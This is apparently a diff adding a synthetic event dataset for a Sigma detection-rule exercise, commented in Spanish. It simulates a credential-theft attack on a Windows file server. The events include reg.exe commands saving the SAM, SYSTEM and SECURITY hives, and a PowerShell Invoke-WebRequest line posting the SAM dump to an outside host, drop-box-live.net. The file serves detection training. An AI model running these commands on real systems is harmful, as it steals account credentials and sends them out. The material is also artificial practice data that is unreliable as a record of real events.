@@ -1,0 +1,100 @@
+# Ataque 027: reg save de SAM/SYSTEM/SECURITY (spec B6 §7 — sección Práctica Sigma)
+#
+# 🔒 Dataset de la pista Sigma. Lo lee el motor, no la consola.
+# Formato: events.yaml (cadena) + noise.yaml (ruido del escenario,
+# vacío acá). Los FP se miden contra sigma-datasets/benign-*.
+#
+# Anti-spoiler: host, usuario, artefactos e ids propios — nada de
+# datos de SC-001 ni de ningún otro escenario del camino.
+- id: ax-027-e01
+  ts: '2026-05-27T02:44:09Z'
+  type: process_creation
+  host: SRV-FILE-03
+  user: ACME\adm.costa
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5010
+  process:
+    image: C:\Windows\System32\reg.exe
+    pid: 5044
+    cmdline: reg.exe save HKLM\SAM C:\ProgramData\up\sam.hiv
+  integrity: Medium
+- id: ax-027-e02
+  ts: '2026-05-27T02:44:11Z'
+  type: file_create
+  host: SRV-FILE-03
+  user: ACME\adm.costa
+  process:
+    image: C:\Windows\System32\reg.exe
+    pid: 5044
+  file:
+    path: C:\ProgramData\up\sam.hiv
+    name: sam.hiv
+  hashes:
+    sha256: 0d4a7c2e9b1f3056d4a7c2e9b1f3056d4a7c2e9b1f3056d4a7c2e9b1f3056d4a
+- id: ax-027-e03
+  ts: '2026-05-27T02:44:16Z'
+  type: process_creation
+  host: SRV-FILE-03
+  user: ACME\adm.costa
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5010
+  process:
+    image: C:\Windows\System32\reg.exe
+    pid: 5070
+    cmdline: reg.exe save HKLM\SYSTEM C:\ProgramData\up\system.hiv
+  integrity: Medium
+- id: ax-027-e04
+  ts: '2026-05-27T02:44:19Z'
+  type: file_create
+  host: SRV-FILE-03
+  user: ACME\adm.costa
+  process:
+    image: C:\Windows\System32\reg.exe
+    pid: 5070
+  file:
+    path: C:\ProgramData\up\system.hiv
+    name: system.hiv
+- id: ax-027-e05
+  ts: '2026-05-27T02:44:30Z'
+  type: process_creation
+  host: SRV-FILE-03
+  user: ACME\adm.costa
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5010
+  process:
+    image: C:\Windows\System32\reg.exe
+    pid: 5096
+    cmdline: reg.exe save HKLM\SECURITY C:\ProgramData\up\security.hiv
+  integrity: Medium
+- id: ax-027-e06
+  ts: '2026-05-27T02:45:02Z'
+  type: process_creation
+  host: SRV-FILE-03
+  user: ACME\adm.costa
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 5010
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 5140
+    cmdline: powershell.exe -nop -c "Invoke-WebRequest -Uri http://drop-box-live.net/up -Method POST -InFile
+      C:\ProgramData\up\sam.hiv"
+  integrity: Medium
+- id: ax-027-e07
+  ts: '2026-05-27T02:45:10Z'
+  type: network_connection
+  host: SRV-FILE-03
+  user: ACME\adm.costa
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 5140
+  dst:
+    ip: 185.244.77.200
+    port: 443
+    hostname: drop-box-live.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 65536
